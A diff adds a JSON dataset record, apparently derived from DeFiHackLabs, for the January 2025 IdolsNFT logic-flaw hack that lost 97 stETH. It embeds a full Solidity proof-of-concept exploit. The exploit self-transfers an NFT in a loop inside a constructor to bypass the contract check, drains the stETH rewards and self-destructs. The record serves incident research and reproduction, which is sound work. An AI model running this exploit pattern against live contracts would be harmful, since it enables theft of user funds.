@@ -1,0 +1,28 @@
+{
+  "id": "defihack_20250114_idolsnft",
+  "slug": "idolsnft_logicflaw",
+  "vuln_type": "Logic Flaw",
+  "protocol_name": "IdolsNFT",
+  "attack_date": "2025-01-14",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "IdolsNFT - Logic Flaw - Lost: 97 stETH - Lost: 97 stETH",
+  "poc_template": "// SPDX-License-Identifier: UNLICENSED\npragma solidity ^0.8.15;\n\nimport \"../basetest.sol\";\nimport \"../interface.sol\";\n\n// @KeyInfo - Total Lost : 97 stETH\n// Attacker : https://etherscan.io/address/0xe546480138d50bb841b204691c39cc514858d101\n// Attack Contract : https://etherscan.io/address/0x22d22134612c0741ebdb3b74a58842d6e74e3b16\n// Vulnerable Contract : https://etherscan.io/address/0x439cac149b935ae1d726569800972e1669d17094\n// Attack Tx : https://etherscan.io/tx/0x5e989304b1fb61ea0652db4d0f9476b8882f27191c1f1d2841f8977cb8c5284c\n\n// @Info\n// Vulnerable Contract Code : https://etherscan.io/address/0x439cac149b935ae1d726569800972e1669d17094#code\n\n// @Analysis\n// Post-mortem : https://rekt.news/theidolsnft-rekt\n// Twitter Guy : https://x.com/TenArmorAlert/status/1879376744161132981\n// Hacking God : N/A\npragma solidity ^0.8.0;\n\naddress constant IDOLS_NFT = 0x439cac149B935AE1D726569800972E1669d17094;\naddress constant ATTACKER = 0xE546480138D50Bb841B204691C39cC514858d101;\naddress constant ATTACKER_2 = 0x8152970a81f558d171a22390E298B34Be8d40CF4;\naddress constant ST_ETH = 0xae7ab96520DE3A18E5e111B5EaAb095312D7fE84;\nuint256 constant TOKEN_ID = 940;\n\ncontract IdolsNFT is BaseTestWithBalanceLog {\n    uint256 blocknumToForkFrom = 21624139 - 1;\n\n    function setUp() public {\n        vm.createSelectFork(\"mainnet\", blocknumToForkFrom);\n        //Change this to the target token to get token balance of,Keep it address 0 if its ETH that is gotten at the end of the exploit\n        fundingToken = ST_ETH;\n    }\n\n    function testExploit() public balanceLog {\n        address contractAddress = vm.computeCreateAddress(address(this), vm.getNonce(address(this)));\n\n        vm.prank(ATTACKER);\n        IIDOLS(IDOLS_NFT).safeTransferFrom(ATTACKER, contractAddress, TOKEN_ID);\n\n        new AttackContract();\n\n        // This process repeated 15 times between block 21624128 and block 21626362\n        // ref: https://etherscan.io/txs?a=0xe546480138d50bb841b204691c39cc514858d101&p=3\n    }\n}\n\ncontract AttackContract {\n    // Put code in the constructor will bypass the Address.isContract() check\n    constructor() {\n        for (uint256 i = 0; i < 2000; i++) {\n            uint256 totalRewards = IIDOLS(IDOLS_NFT).allocatedStethRewards();\n            uint256 rewardPerGod = IIDOLS(IDOLS_NFT).rewardPerGod();\n            if (rewardPerGod > totalRewards) {\n                break;\n            }\n            // Transferring an NFT gives rewards to both sender and receiver.\n            // Using safeTransferFrom with same sender/receiver exploits this to earn rewards\n            // without actually losing the NFT token\n            IIDOLS(IDOLS_NFT).safeTransferFrom(address(this), address(this), TOKEN_ID);\n        }\n\n        // Transfer all stETH and NFT token back to attacker\n        uint256 stEthAmount = IERC20(ST_ETH).balanceOf(address(this));\n        IERC20(ST_ETH).transfer(msg.sender, stEthAmount);\n        IIDOLS(IDOLS_NFT).safeTransferFrom(address(this), ATTACKER, TOKEN_ID);\n        IERC20(ST_ETH).approve(ATTACKER_2, type(uint256).max);\n        IERC20(ST_ETH).approve(msg.sender, type(uint256).max);\n\n        // Self-destruct the contract\n        selfdestruct(payable(msg.sender));\n    }\n}\n\ninterface IIDOLS is IERC721 {\n    function allocatedStethRewards() external view returns (uint256);\n    function rewardPerGod() external view returns (uint256);\n}\n",
+  "metadata": {
+    "attacker": "",
+    "attack_contract": "",
+    "victim_contract": "",
+    "attack_tx": "",
+    "references": [],
+    "sol_path": "src/test/2025-01/IdolsNFT_exp.sol",
+    "source_repo": "DeFiHackLabs",
+    "is_unlisted": false,
+    "lost_amount": "97 stETH"
+  }
+}
